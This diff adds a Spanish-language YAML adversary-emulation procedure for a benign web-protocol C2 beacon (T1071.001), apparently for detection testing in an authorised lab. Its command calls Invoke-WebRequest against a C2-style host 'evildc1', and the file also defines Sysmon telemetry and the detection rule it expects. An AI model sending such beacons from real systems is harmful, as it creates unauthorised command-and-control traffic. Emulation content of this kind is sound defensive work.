@@ -1,0 +1,37 @@
+# T1071.001 - Canal C2 por protocolo web (beacon benigno)
+# Procedimiento de fase 2. Benigno, en laboratorio autorizado. El marcador viaja
+# en la linea de comandos (Sysmon EID 1) para correlacion de nivel 1.
+id: proc-web-c2
+version: 1.0.0
+technique_id: T1071.001
+tactics: [command-and-control]
+name: 'Canal C2 por protocolo web (beacon benigno)'
+description: 'Canal C2 por protocolo web (beacon benigno) (emulacion benigna, marcador en la linea de comandos).'
+platform: windows
+executor: powershell
+risk: R3
+source: propio
+license: interno
+port: 80
+command: |
+  Write-Output "aidversary-run:{marker}"
+  powershell -Command "Write-Output aidversary-run:{marker}; Invoke-WebRequest -UseBasicParsing -Uri http://evildc1/aidv/{marker} | Out-Null"
+cleanup: |
+  Write-Output "aidversary-run:{marker}"
+  cmd /c echo aidversary-cleanup:{marker} (sin residuo local que limpiar)
+cleanup_verify: 'cmd /c echo verificado-sin-residuo:{marker}'
+requires:
+  - 'ejecucion(evildev, jdoe)'
+provides:
+  - 'c2(evildev)'
+telemetry:
+  - description: 'Creacion de proceso con el marcador: Invoke-WebRequest'
+    logsource: sysmon
+    event_id: 1
+    indicators: ['{marker}', 'Invoke-WebRequest']
+    native_query:
+      splunk: 'search index={index} {host} EventCode=1 "{marker}" Invoke-WebRequest'
+expected_detections:
+  - rule_name: 'AIDV Web Protocol C2 Beacon'
+    technique_id: T1071.001
+    description: 'Deteccion de Canal C2 por protocolo web (beacon benigno).'
